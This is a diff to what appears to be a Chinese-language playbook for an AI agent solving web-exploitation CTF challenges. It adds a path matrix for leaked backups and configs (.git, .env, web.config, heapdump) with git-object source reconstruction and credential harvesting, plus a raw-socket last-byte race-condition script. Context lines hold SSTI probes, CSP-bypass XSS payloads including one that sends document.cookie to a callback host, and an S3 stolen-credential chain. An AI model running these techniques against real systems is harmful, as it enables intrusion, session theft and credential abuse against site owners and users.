@@ -38,6 +38,14 @@ SSTI 探测载荷：`{{7*7}}` / `${7*7}` / `<%=7*7%>` / `#{7*7}` 定引擎（Jin
 ## 隐藏入口快速枚举（hidden endpoints enumeration）
 常规字典扫描之外的高命中顺序：① `robots.txt`、`sitemap.xml`；② 下载全部 JS 后 `grep -oE '"/[a-zA-Z0-9_/.-]+"'` 提取硬编码端点，同时看注释里的版本号/开发者提示/接口占位；③ 探测隐藏注册、密码重置、账号恢复参数（`?debug=`、`?source=`、`?backup=`、`?admin=`）；④ 检查 Cookie 字段签名与序列规律（Base64 序列化字段、递增 ID、可预测 token）用于伪造会话/越权；⑤ 备份文件族（`index.php.bak`、`.git/`、`www.zip`、`config.php~`）用 `ffuf` 常见后缀字典补充。HTML 结构化解析**已装 `lxml`**（比 requests 内置解析器更快更稳）：`python_exec` `from lxml import html; t = html.fromstring(resp.text); links = t.xpath('//a/@href')`，同法提取 `//form/@action`、`//input/@name`、`//script/@src` 与 HTML 注释 `//comment()`，判定：xpath 返回非空列表即新端点线索，仍须 `http_client`/`bash_exec` 实证可达再入拓扑。这类隐藏入口常对应 Deprecated Developers / URL Bookmarks / Auth / Trading Platform 类题型的失分点。
 
+## 默认配置与备份导出文件路径矩阵（default configuration backup files web.config settings.py .git .bak export endpoint）
+- **触发信号**：Web 入口无已知凭据/无注入点，或有版本号/注释/调试页等源码泄露线索；默认配置与公开存储排在爆破前（优先级见 cloud_lateral_source「有界命令纪律」节逻辑面清单）。
+- **依赖**：`ffuf -w /app/wordlists/common_web.txt -t 20 -maxtime 25`、`curl -s --max-time 10`、`code_inspect read_lines`（下载后精读）；探测前先打 3~5 个不存在路径建软 404 基线，只跟进与基线有差异的响应。
+- **路径矩阵**（按栈分组逐组探测，全参数化）：① 通用备份：`/backup`、`/backups`、`/db.sql`、`/dump.sql`、`/www.zip`、`/web.zip`、`/site.tar.gz`、`/html.zip`、`index.php.bak`、`config.php.bak`、`*.swp`、`*~`；② 版本控制/系统泄露：`/.git/config`、`/.git/HEAD`、`/.svn/entries`、`/.DS_Store`、`/.idea/workspace.xml`；③ Java/.NET：`/WEB-INF/web.xml`、`/WEB-INF/classes/application.properties`、`/WEB-INF/classes/db.properties`、`/actuator/env|heapdump|mappings`、`/web.config`、`/Web.config`、`/bin/`、`/trace.axd`；④ Python：`/settings.py`、`/app/settings.py`、`/config.py`、`/requirements.txt`、Django debug 404 页（直泄 settings 与路径）；⑤ PHP：`/.env`、`/.env.bak`、`/phpinfo.php`、`/composer.json`；⑥ 导出/调试接口：`/export`、`/api/export`、`/admin/export`、`/api/v1/export`、`/swagger`、`/swagger-ui.html`、`/v2/api-docs`、`/openapi.json`、`/graphql`、`/druid/index.html`。
+- **成功 oracle**：响应 200 且 body 超出软 404 基线——`web.config` 返回 `<configuration>` XML、`.git/config` 返回 `[core]`、`.env` 返回 `KEY=VALUE` 行、`settings.py` 返回 Python 源码、`heapdump`/`/api-docs` 为大体积 JSON。命中后 `code_inspect` 找 DB/JWT/SMTP 凭据与内部路由，凭据记 `fact` 并入凭据复用矩阵（cloud_lateral_source「状态持续管理」节）；`/.git/config` 命中后逐对象 `curl http://<TARGET>/.git/objects/<2位>/<38位hex>` 下载 + `python_exec` zlib 解包重建源码（不假设 git CLI 可用）。
+- **鉴权逻辑排查清单**（拿到源码/泄露文件后同轮做）：`code_inspect search` `middleware|@app\.route|login_required|require_|permitAll|anonymous|whitelist`——找未挂鉴权中间件的路由（`/api/*` 直挂、debug/health/export 例外放行）、JWT secret 硬编码、签名校验只验 sign 不验 user/路径、OPTIONS/HEAD 放行旁路、`/admin/*` 与 `/api/admin/*` 双路由鉴权不一致。
+- **失败停损**：`ffuf` 一轮无差异组 → 换攻击面；同一面 2~3 步无新证据即 `rule_out`（纪律同 cloud_lateral_source R-1 节）；**oracle 未建立（无差异基线）前禁止长字典穷举**。
+
 ## XSS CSP 策略绕过与 Bot 交互（XSS CSP bypass nonce hash jsonp base dom clobbering unsafe-eval）
 触发指纹：响应头含 `Content-Security-Policy` 或控制台报 `Refused to execute inline script`（无 CSP 直接 XSS 免绕）。工具：`http_client`/`curl -sI` 抓头全文解析、`batch_probe fuzz_payloads` 扫变体、`callback_listener` 收外带、`browser_inspect navigate` 复现 Bot 渲染。按 `script-src` 缺口顺序突破：① `'unsafe-inline'` → 直接 `<script>`；② `'unsafe-eval'` → `<script>Function("alert(1)")()</script>` 或老版 `angular.js` `{{constructor.constructor('alert(1)')()}}` 配 `ng-app`；③ 白名单域（`cdn.jsdelivr.net`、`ajax.googleapis.com`、`www.google.com/complete/search`）→ JSONP 回调 `<script src="https://<域>/<path>?callback=alert(1)">`（可用 `ffuf` 枚举白名单域 JSONP 路径）；④ `nonce` 劫持 → 检查页面已带 `nonce=` 脚本或 `innerHTML` 同文档继承，`strict-dynamic` 配 `document.write('<script src=//<回调>>')`；⑤ `base-uri` 缺失 → `<base href="//<回调域>/">` 劫持相对脚本加载；⑥ DOM Clobbering → `<a id=x><a id=x name=y>` 或 `<form id=x><input name=id>` 劫持全局变量与 `getElementById`。外带统一 `callback_listener start` → `<img src="http://<回调>/c?d="+encodeURIComponent(document.cookie)>` → `poll`。成功：alert 回显、Bot 返回 Flag 或 `poll` 收到 Cookie；`Refused` 连续 3 变体无差异记 `dead`。
 
@@ -72,6 +80,29 @@ def reader():
 ts=[threading.Thread(target=writer) for _ in range(4)]+[threading.Thread(target=reader) for _ in range(6)]; [t.start() for t in ts]; [t.join() for t in ts]
 ```
 判定信号：任一响应含 `X_MARKER` 或命令输出（`uid=`/Flag 正文）即命中 → 立即 `hit.set()` 收敛并固化参数重放收 Flag；写线程 4~8 条 + 读线程 4~10 条起步，30s 无果加写线程密度或换 multipart 端点；LFI 点参数名（`page/file/path`）与 session 文件名 `/tmp/sess_<SID>` 先用 `php://filter` 读源码确认。脚本结构：写/读双线程共享 `Event` 停止，读线程命中即全局退出，防挂死。
+
+## 单包末字节竞态同步骨架（single packet last byte race TOCTOU raw socket race_burst barrier）
+触发指纹：兑换码/优惠券/限购/余额转账类 TOCTOU 接口，`batch_probe race_burst` 齐射后状态分布无差异组（N 路全部同状态码同长度）或仅偶发 1~2 次命中——race_burst 的同步是应用层 `Event` 屏障整请求齐发，每连接建连/TLS 握手抖动带来毫秒级离散，且 burst ≤30、无法预热连接后留尾字节，极窄竞态窗口打不齐。此时改 `python_exec` 裸 socket 末字节同步：全部连接先发「除末 26 字节外的完整请求」（服务端因 Content-Length 不足只缓存不解析），再一个紧密循环补发末 26 字节，把 N 路触发时刻压到近似同拍。依赖：`python_exec` 标准库 socket（HTTPS 场景 `ssl.wrap_socket` 包一层后同法）；`<TARGET>`/`<PATH>`/`<CODE>`/`<USER>` 全参数化占位。骨架（`save_name` 复用，`timeout` 内收敛）：
+```python
+import socket, time
+HOST, PORT, PATH = "<TARGET>", 80, "<PATH>"           # HTTPS: s = ssl.wrap_socket(s) 后同法
+N, TAIL = 20, 26                                       # 并发路数 / 留尾字节数（26 为经验值）
+BODY = "code=<CODE>&user=<USER>"                       # 竞态载荷；长度须 >= TAIL，不足加无关键凑长
+req = (f"POST {PATH} HTTP/1.1\r\nHost: {HOST}\r\n"
+       "Content-Type: application/x-www-form-urlencoded\r\n"
+       f"Content-Length: {len(BODY)}\r\nConnection: close\r\n\r\n{BODY}").encode()
+head, tail = req[:-TAIL], req[-TAIL:]                  # 末 26 字节留到齐射时补发
+socks = []
+for _ in range(N):
+    s = socket.create_connection((HOST, PORT), timeout=5)
+    s.setsockopt(socket.IPPROTO_TCP, socket.TCP_NODELAY, 1)
+    s.sendall(head); socks.append(s)
+time.sleep(1.5)                                        # 等 head 全部落地被服务端缓存（请求不完整不解析）
+for s in socks: s.sendall(tail)                        # 紧密循环补发尾字节，N 路离散≈同拍
+for i, s in enumerate(socks):
+    s.settimeout(5); print(i, s.recv(1024)[:160]); s.close()
+```
+成功判定 oracle：N 路响应出现恰好 1 个成功状态（200/成功文案/Set-Cookie 会话）+ N-1 个失败（409/`already`/`duplicate` 文案），或共享资源计数仅 +1——单赢家分布即竞态命中，立即固化参数重放收 Flag。失败停损/回退：3 轮仍无差异组 → 记 `rule_out` 本竞态窗口；回退顺序为 race_burst（burst 拉满 30）→ 换攻击面（服务端幂等键/上限逻辑/其他参数位）。注意：留尾必须切进 body（BODY ≥26 字节），只留头部 CRLF 会被部分服务器提前解析导致同步失效；`tail` 补发前若任一 socket 已被服务端超时关闭（`BrokenPipeError`），缩短 sleep 或降 N 重试。
 
 ## S3 对象存储凭据泄露与内部路由串联（S3 aws credentials sts bucket enum internal api）
 排查链：① 拿到疑似凭据（env 泄露 `.env`/`appsettings`/`.aws/credentials`/JS 里的 `AKIA...`）先验活——**已装 boto3**：`python_exec` `import boto3; boto3.Session(aws_access_key_id=<AK>, aws_secret_access_key=<SK>, aws_session_token=<TOKEN>).client("s3").list_buckets()`（InvalidAccessKeyId/AccessDenied 差异区分 AKI 无效与权限不足，可用 sts get_caller_identity 验身份；对象级收割用 boto3 `list_objects_v2`（NextContinuationToken 分页翻尽）+ `get_object(...)['Body'].read()` 读关键对象，AccessDenied（403）≠凭据无效，是桶/对象级策略——换前缀/换桶枚举，口径与 cloud_lateral_source.md boto3 节一致）；aws CLI 二进制仍**未装，勿调 `aws` 命令**。手签 SigV4（下）保留为对照与无 boto3 场景备选，统一标准库 `hmac`/`hashlib` 签名 + 已装 `httpx` 发请求（脚本 `save_name` 复用）：
